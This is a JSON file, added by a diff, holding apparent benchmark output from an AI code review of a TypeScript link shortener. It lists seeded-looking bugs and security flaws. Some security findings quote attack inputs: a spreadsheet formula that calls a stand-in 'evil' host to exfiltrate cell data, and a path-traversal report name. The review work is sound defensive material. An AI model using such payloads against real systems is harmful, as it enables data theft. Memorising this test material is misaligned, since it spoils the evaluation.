@@ -1,0 +1,526 @@
+{
+ "run": "20261205-011605",
+ "task": "code",
+ "target": "typescript",
+ "model": "ollama-direct@ergo:cloud",
+ "repeat": "1",
+ "rounds": [
+  {
+   "findings": [
+    {
+     "file": "src/store.ts",
+     "line": 47,
+     "title": "Expiry check is inverted, deleting live links and serving expired ones",
+     "description": "`Date.now() < link.expiresAt` is true for a link that is still valid, so the first resolve of any live link deletes it and returns undefined. Expired links fall through, increment hits, and return their target until the janitor happens to prune them. Every redirect destroys a valid link.",
+     "lens": "review-bugs",
+     "severity": "critical"
+    },
+    {
+     "file": "src/auth.ts",
+     "line": 37,
+     "title": "verify never checks expiresAt",
+     "description": "The method documents that a session whose lifetime has run out returns undefined, but it only compares the token. Sessions remain valid indefinitely (until process restart), so the 12-hour lifetime set by issue() is never enforced.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "src/auth.ts",
+     "line": 78,
+     "title": "Missing Authorization header crashes the request handler",
+     "description": "`header!.split(\" \")` dereferences a value that is undefined whenever the header is absent. main.handle calls bearerToken unconditionally for every request, so any request without an Authorization header throws a TypeError instead of receiving a 401.",
+     "lens": "review-bugs",
+     "severity": "high"
+    },
+    {
+     "file": "src/auth.ts",
+     "line": 51,
+     "title": "requireAdmin admits non-admins and rejects admins",
+     "description": "`allowed.indexOf(session.role)` returns 0 for \"admin\" (falsy), so admins are rejected, while any unknown role returns -1 (truthy) and is allowed. Only \"owner\" (index 1) behaves as intended.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/main.ts",
+     "line": 85,
+     "title": "Malformed JSON body escapes the 400 handler",
+     "description": "JSON.parse(req.body) runs before the try block. A syntactically invalid body throws an uncaught exception, so the request fails instead of receiving the intended 400 response.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/main.ts",
+     "line": 97,
+     "title": "Missing code query parameter crashes /l",
+     "description": "`req.query[\"code\"]!.toLowerCase()` dereferences undefined when the code parameter is absent, throwing a TypeError instead of returning a 400 or 404.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/main.ts",
+     "line": 86,
+     "title": "Invalid ttl creates a link that never expires",
+     "description": "`parseInt(payload.ttl)` is not validated. A non-numeric ttl produces NaN for expiresAt; every expiry comparison with NaN is false, so neither resolve nor the janitor ever treats the link as expired. Inputs such as \"1abc\" are also silently accepted as one hour.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/main.ts",
+     "line": 160,
+     "title": "Report without a name writes links.csv but reads .csv",
+     "description": "exportCsv defaults an empty name to \"links\", while readReport is called with the original empty name and reads `.csv`. GET /report with no `name` therefore writes the report and then fails with 500.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/main.ts",
+     "line": 159,
+     "title": "CSV report silently truncates to 1,000 links",
+     "description": "`store.page(0, 1000)` returns at most 1,000 links, but exportCsv documents that the report carries every owner's links. Stores with more than 1,000 links produce an incomplete report with no indication.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/main.ts",
+     "line": 149,
+     "title": "hits_per_link is null on an empty store",
+     "description": "`store.totalHits() / store.size()` divides by zero when there are no links, producing NaN; JSON.stringify serializes NaN as null, so /stats returns `\"hits_per_link\": null`.",
+     "lens": "review-bugs",
+     "severity": "low"
+    },
+    {
+     "file": "src/store.ts",
+     "line": 34,
+     "title": "First link for an owner sets quota to NaN",
+     "description": "`this.quota[owner]! + 1` reads undefined for a new owner; the non-null assertion has no runtime effect, so undefined + 1 is NaN. Every owner's quota becomes NaN on their first create and stays NaN.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/store.ts",
+     "line": 57,
+     "title": "rename validates the source code twice and never validates the destination",
+     "description": "Lines 57-58 call validateCode(from) twice; `to` is never checked. A link can be renamed to an empty, overlong, or invalid-character code, bypassing the documented 4-32 character invariant.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/store.ts",
+     "line": 98,
+     "title": "successRate can only return 0 or 100",
+     "description": "`Math.floor(used / size) * 100` floors the fraction before scaling. Any partially used store yields 0, and only a fully used store yields 100.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/store.ts",
+     "line": 110,
+     "title": "delete does not return the owner's quota slot",
+     "description": "The method documents that deleting a link frees a quota slot, but it only removes the link from the map; `this.quota` is never decremented. The remove and prune paths also leave quota untouched, so per-owner counts only grow.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/store.ts",
+     "line": 116,
+     "title": "Leaderboard is sorted least-followed first",
+     "description": "The comparator returns 1 when a.hits > b.hits, which orders higher-hit links later. `top(n)` therefore returns the least-followed links, contradicting its contract.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/store.ts",
+     "line": 122,
+     "title": "byOwner matches substrings instead of the exact owner",
+     "description": "`l.owner.includes(owner)` returns links whose owner name merely contains the query (for example \"ann\" matches \"anna\"), and an empty owner string matches every link. archiveAll can consequently write one owner's links into another owner's file.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/store.ts",
+     "line": 134,
+     "title": "extend revives expired links",
+     "description": "The doc says an already-expired link stays expired, but the implementation unconditionally sets `expiresAt = Date.now() + ttlMs`, resurrecting dead codes.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/store.ts",
+     "line": 142,
+     "title": "quotas exposes the internal object despite promising a snapshot",
+     "description": "The method returns `this.quota` directly. Any caller that mutates the returned object mutates the store's quota state, violating the documented snapshot guarantee.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/store.ts",
+     "line": 150,
+     "title": "importAll is not atomic",
+     "description": "Validation and insertion happen in the same loop. If a later link is invalid, earlier links are already stored, leaving a partial import. The method also silently overwrites existing codes and does not update quota counts.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/store.ts",
+     "line": 165,
+     "title": "prune reports remaining links instead of the removed count",
+     "description": "The method increments `removed` but returns `this.links.size`, so callers receive the number of surviving links rather than how many were pruned.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/cache.ts",
+     "line": 47,
+     "title": "Eviction is FIFO, not least-recently-used, and updates evict unrelated entries",
+     "description": "`entries.keys().next().value` is the oldest insertion, ignoring the `used` timestamp maintained by get, so a hot entry can be evicted while cold entries remain. Setting an existing code while at capacity also evicts another entry even though the cache size would not grow.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/cache.ts",
+     "line": 57,
+     "title": "Stale timers delete refreshed entries and the timer map grows forever",
+     "description": "set replaces an entry without clearing its previous timeout, and delete never clears the timeout or removes it from `timers`. An old timer can fire after a code is re-cached and delete the fresh entry, and every distinct code leaves a permanent entry in `timers`.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/cache.ts",
+     "line": 84,
+     "title": "utilization reports only 0 or 100",
+     "description": "`Math.floor(size / limit) * 100` floors the ratio first, so any partially filled cache reports 0 and only a completely full cache reports 100.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/cache.ts",
+     "line": 90,
+     "title": "keys always returns an empty array",
+     "description": "`for (const key in this.entries)` uses for-in, which enumerates object properties; a Map stores its entries internally and has no enumerable properties, so the loop never runs.",
+     "lens": "review-bugs",
+     "severity": "low"
+    },
+    {
+     "file": "src/config.ts",
+     "line": 31,
+     "title": "loadConfig mutates the exported defaults",
+     "description": "`const cfg = DEFAULT_CONFIG` aliases the shared object, so every environment override permanently changes DEFAULT_CONFIG. Later loadConfig calls inherit earlier calls' values for variables no longer set, and other importers see the mutated defaults.",
+     "lens": "review-bugs",
+     "severity": "low"
+    },
+    {
+     "file": "src/config.ts",
+     "line": 42,
+     "title": "Invalid LINKD_TIMEOUT_MS still overwrites the default with NaN",
+     "description": "The NaN branch logs \"keeping default\" but the assignment `cfg.timeoutMs = ms` runs unconditionally. The resulting NaN also slips past validate because `NaN <= 0` is false.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/config.ts",
+     "line": 46,
+     "title": "LINKD_CACHE_TTL_MS is multiplied by 1000 despite being documented as milliseconds",
+     "description": "The doc says the variable is milliseconds, but the code computes `Number(value) * 1000`, making the TTL 1000x too long (for example 300000 becomes about 3.5 days).",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/config.ts",
+     "line": 56,
+     "title": "LINKD_FETCH_LIMIT is parsed but never applied",
+     "description": "The value is read into a local and discarded via `void limit`; `cfg.fetchLimit` is never assigned, so the environment variable has no effect.",
+     "lens": "review-bugs",
+     "severity": "low"
+    },
+    {
+     "file": "src/config.ts",
+     "line": 112,
+     "title": "validate always returns true",
+     "description": "Problems are logged but the function returns true unconditionally, so invalid ports, negative cache sizes, and non-positive timeouts never fail startup as documented. NaN values also pass every comparison.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/export.ts",
+     "line": 16,
+     "title": "CSV fields are not escaped, corrupting round-trips",
+     "description": "exportCsv interpolates code, target, and owner directly into comma-separated rows, and parseReport splits on every comma with no quote handling. A valid target such as `https://example.com/a,b` shifts columns and produces wrong fields when read back; newlines in values create bogus rows.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/export.ts",
+     "line": 69,
+     "title": "parseReport emits a phantom empty row for every report",
+     "description": "exportCsv terminates the final row with a newline, so `body.split(\"\\n\")` ends with an empty string. The loop pushes a row of empty strings for that trailing line, so a report with N links parses to N+1 rows.",
+     "lens": "review-bugs",
+     "severity": "low"
+    },
+    {
+     "file": "src/export.ts",
+     "line": 45,
+     "title": "Snapshot temp file uses a fixed shared path",
+     "description": "The temp path is always `/tmp/linkd-snapshot.json`. Concurrent snapshots clobber each other, and renameSync fails with EXDEV whenever /tmp and the export directory are on different filesystems (common when /tmp is tmpfs), so the snapshot never lands.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/worker.ts",
+     "line": 25,
+     "title": "Janitor never invalidates the cache",
+     "description": "The cache parameter is unused; expired links are removed from the store but any cached target remains resolvable until its own TTL. Deleted or expired codes can keep redirecting through the cache.",
+     "lens": "review-bugs",
+     "severity": "low"
+    },
+    {
+     "file": "src/worker.ts",
+     "line": 49,
+     "title": "warmCache resolves before its probes finish",
+     "description": "`pairs.forEach(async ...)` discards the promises, so warmCache returns immediately; cache writes happen later, and probe rejections become unhandled rejections. The documented contract that it resolves once every probe has finished is not met.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/worker.ts",
+     "line": 60,
+     "title": "checkTargets rejects instead of returning the failing target",
+     "description": "probe signals failure by throwing, and Promise.all propagates that rejection, so the function never returns the failing target as documented. The `!results[i]` branch is dead because probe never returns false, and the remaining probes are not abandoned.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/worker.ts",
+     "line": 71,
+     "title": "flushAudit neither waits nor retries",
+     "description": "The doc promises a sync retried until it succeeds, but the implementation calls `write()` once without await or catch. Failures are unhandled and the caller cannot know when or whether the write completed.",
+     "lens": "review-bugs",
+     "severity": "medium"
+    },
+    {
+     "file": "src/worker.ts",
+     "line": 77,
+     "title": "countForOwner returns NaN for owners with no entry",
+     "description": "`quotas[owner] + 0` evaluates to NaN when the owner is absent, so the quota dashboard shows NaN instead of 0.",
+     "lens": "review-bugs",
+     "severity": "low"
+    },
+    {
+     "file": "src/export.ts",
+     "line": 45,
+     "title": "Concurrent snapshot writers share one temporary file",
+     "description": "Every writer uses the fixed path /tmp/linkd-snapshot.json. If two processes or worker threads overlap, one writer can rename the file after the other has written it, publishing the wrong payload; the second rename can then fail with ENOENT. Overlapping writes can also leave mixed contents, so the snapshot operation is not atomic across writers.",
+     "lens": "review-concurrency",
+     "severity": "high"
+    },
+    {
+     "file": "src/worker.ts",
+     "line": 71,
+     "title": "Audit writes are fire-and-forget despite the durability contract",
+     "description": "The promise returned by write() is discarded, so flushAudit returns before the audit record is durable and callers cannot observe completion. A rejected write is never retried and becomes an unhandled rejection, which can terminate a Node process; the caller has no way to catch or recover from the failed sync.",
+     "lens": "review-concurrency",
+     "severity": "high"
+    },
+    {
+     "file": "src/cache.ts",
+     "line": 57,
+     "title": "Stale cache timers can delete refreshed entries",
+     "description": "set() replaces the timers-map entry without clearing the previous timeout, and delete() does not cancel the scheduled callback. For example, setting a code at t=0 with a 100 ms TTL and refreshing it at t=50 leaves the first timer armed; at t=100 it deletes the refreshed entry 50 ms early. Delete-then-re-add has the same problem. Timer IDs also remain in the timers map after firing, so that map grows even though the entry map is bounded.",
+     "lens": "review-concurrency",
+     "severity": "medium"
+    },
+    {
+     "file": "src/worker.ts",
+     "line": 49,
+     "title": "warmCache does not await the probes it starts",
+     "description": "The async callbacks passed to forEach have their promises discarded. warmCache therefore resolves after starting the probes rather than after every probe and cache insertion has finished, so a caller awaiting it can proceed with a cold or partially warmed cache. A rejected probe also produces an unhandled rejection instead of failing warmCache.",
+     "lens": "review-concurrency",
+     "severity": "medium"
+    },
+    {
+     "file": "src/main.ts",
+     "line": 139,
+     "title": "Admin endpoint authorizes on a client-supplied header",
+     "description": "adminQuotas grants access when the request contains `x-admin: true` instead of checking the authenticated session's role. Any authenticated user can send that header and read every owner's quota data, so the admin boundary is trivially bypassed.",
+     "lens": "review-security",
+     "severity": "high"
+    },
+    {
+     "file": "src/main.ts",
+     "line": 117,
+     "title": "DELETE /links has no ownership check",
+     "description": "The handler passes the caller-supplied code straight to store.delete, and store.delete does not compare the link owner with the session. Any authenticated user can enumerate codes via GET /links and delete other users' links, despite the comment stating only the creator may delete a link.",
+     "lens": "review-security",
+     "severity": "high"
+    },
+    {
+     "file": "src/main.ts",
+     "line": 159,
+     "title": "Any authenticated user can export every owner's links",
+     "description": "The /report endpoint exports store.page(0, 1000) with no owner or role filter, and exportCsv writes every owner's code, target, and owner. A normal user can therefore retrieve the full multi-tenant dataset; the same cross-owner exposure exists in listLinks at line 108.",
+     "lens": "review-security",
+     "severity": "high"
+    },
+    {
+     "file": "src/export.ts",
+     "line": 12,
+     "title": "Report name allows path traversal outside the export directory",
+     "description": "join(dir, name + \".csv\") does not confine the path: a request such as /report?name=../../../../tmp/x writes /tmp/x.csv. The content is attacker-influenced through the link owner/target fields, and any writable .csv file can be overwritten or truncated. archiveAll (line 35) has the same flaw with the user-controlled owner, and readReport (line 60) repeats it for reads.",
+     "lens": "review-security",
+     "severity": "high"
+    },
+    {
+     "file": "src/auth.ts",
+     "line": 38,
+     "title": "Session expiry is never enforced",
+     "description": "verify only compares the token and never checks session.expiresAt, contrary to its documentation. A stolen or leaked token remains valid for the lifetime of the process, well beyond the intended 12 hours, and expired sessions are never purged.",
+     "lens": "review-security",
+     "severity": "high"
+    },
+    {
+     "file": "src/store.ts",
+     "line": 47,
+     "title": "Link expiry condition is inverted",
+     "description": "resolve deletes and rejects links while they are still valid (Date.now() < expiresAt), but lets expired links fall through and return their target. A single request to /l?code=... therefore destroys a valid link (denial of service), and a link that has passed its expiry can still redirect until the janitor happens to sweep it.",
+     "lens": "review-security",
+     "severity": "high"
+    },
+    {
+     "file": "src/auth.ts",
+     "line": 51,
+     "title": "requireAdmin admits non-admins and rejects admins",
+     "description": "indexOf returns 0 for \"admin\" (falsy) and -1 for any unknown role (truthy), so the check is inverted: the admin role is rejected while ordinary and unknown roles are accepted. It is not currently called by main, but it is the documented admin gate; wiring the admin endpoint to it as-is would open the endpoint to everyone.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "src/export.ts",
+     "line": 16,
+     "title": "CSV exports allow spreadsheet formula injection",
+     "description": "Link owner and target are interpolated into CSV without escaping. An attacker can create a link whose owner is a formula such as =HYPERLINK(\"http://evil/\"&A1) or a DDE payload; when support or an administrator opens the report in Excel/LibreOffice, the formula executes and can exfiltrate data or run commands. Embedded commas/newlines also corrupt the report structure.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "src/export.ts",
+     "line": 21,
+     "title": "Export files are not restricted to the service user",
+     "description": "The comment promises the report is readable only by the service user, but writeFileSync is called without a mode, so the file gets 0o666 & ~umask (typically 0644). Any local user can read reports containing every owner's links. runtime.d.ts even declares chmodSync, which is never used.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "src/export.ts",
+     "line": 45,
+     "title": "Predictable /tmp snapshot path enables symlink and race attacks",
+     "description": "writeSnapshot always writes /tmp/linkd-snapshot.json without exclusive creation or a safe mode. A local attacker can pre-create that path as a symlink to any file writable by the service, causing writeFileSync to overwrite the target, or race the rename to substitute attacker-controlled snapshot content.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "src/main.ts",
+     "line": 134,
+     "title": "Open redirect through /out?next=",
+     "description": "The next query parameter is copied directly into the Location header with no validation. An attacker can distribute a trusted-service URL that redirects victims to an arbitrary phishing or malware site, borrowing the service's credibility.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "src/auth.ts",
+     "line": 78,
+     "title": "Missing Authorization header causes an uncaught exception",
+     "description": "bearerToken dereferences header with a non-null assertion, but main.handle calls it for every request before routing. A request with no Authorization header throws TypeError on undefined.split(), producing a 500 and, in a bare Node host, potentially terminating the process, so an unauthenticated caller can repeatedly crash the service.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "src/auth.ts",
+     "line": 22,
+     "title": "Session tokens are generated from predictable Math.random",
+     "description": "The token is derived from Math.random output plus the current time. Math.random is not cryptographically secure and V8's generator state can be recovered from observed outputs, so an attacker who obtains their own token(s) can predict other users' session tokens, contradicting the \"unguessable\" contract.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "src/auth.ts",
+     "line": 28,
+     "title": "Full session tokens are written to logs",
+     "description": "issue logs the bearer token in plaintext. Anyone with access to stdout logs or a log aggregation system can replay the token and hijack the session; because verify ignores expiry, the token remains usable indefinitely.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "src/main.ts",
+     "line": 88,
+     "title": "Link ownership is taken from the request body",
+     "description": "createLink passes payload.owner to the store instead of using the authenticated session. Any user can create links attributed to another owner, polluting that owner's quota and reports and allowing the attacker's destinations to be blamed on the victim.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "src/auth.ts",
+     "line": 73,
+     "title": "Passwords are hashed with unsalted SHA-256",
+     "description": "hashPassword uses a single fast, unsalted SHA-256 round. If the user table is disclosed, attackers can recover passwords quickly with GPU cracking and precomputed rainbow tables.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "src/store.ts",
+     "line": 122,
+     "title": "byOwner matches owners by substring",
+     "description": "l.owner.includes(owner) returns links belonging to other owners whose names contain the query (for example \"ann\" also matches \"joann\", and an empty string matches everyone). Any per-owner export or access decision built on this method leaks other owners' data, contrary to its \"exactly this owner\" contract.",
+     "lens": "review-security",
+     "severity": "medium"
+    },
+    {
+     "file": "src/auth.ts",
+     "line": 16,
+     "title": "Hardcoded fallback secret is used when LINKD_SECRET is unset",
+     "description": "The service silently falls back to the publicly known value \"dev-secret-do-not-use\". The secret is not used by token issuance today, but any current or future consumer of getSecret() (for example request signing) becomes forgeable in any deployment that forgets to set the environment variable.",
+     "lens": "review-security",
+     "severity": "low"
+    },
+    {
+     "file": "src/auth.ts",
+     "line": 87,
+     "title": "secretEquals does not provide the promised constant-time comparison",
+     "description": "The function is documented as not leaking how much of a secret matched, but it uses ===, which can short-circuit on the first differing character. If used for tokens or secrets, timing differences can leak prefix information.",
+     "lens": "review-security",
+     "severity": "low"
+    }
+   ],
+   "steps": [
+    {
+     "usage": {
+      "input_tokens": 31236,
+      "output_tokens": 33874,
+      "cache_read_tokens": 13189
+     },
+     "duration_ms": 86789,
+     "failed": false,
+     "output_bytes": 19434
+    },
+    {
+     "usage": {
+      "input_tokens": 70109,
+      "output_tokens": 25015,
+      "cache_read_tokens": 46731
+     },
+     "duration_ms": 80849,
+     "failed": false,
+     "output_bytes": 3915
+    },
+    {
+     "usage": {
+      "input_tokens": 23826,
+      "output_tokens": 32712,
+      "cache_read_tokens": 6275
+     },
+     "duration_ms": 81374,
+     "failed": false,
+     "output_bytes": 12649
+    }
+   ],
+   "review_errors": []
+  }
+ ]
+}
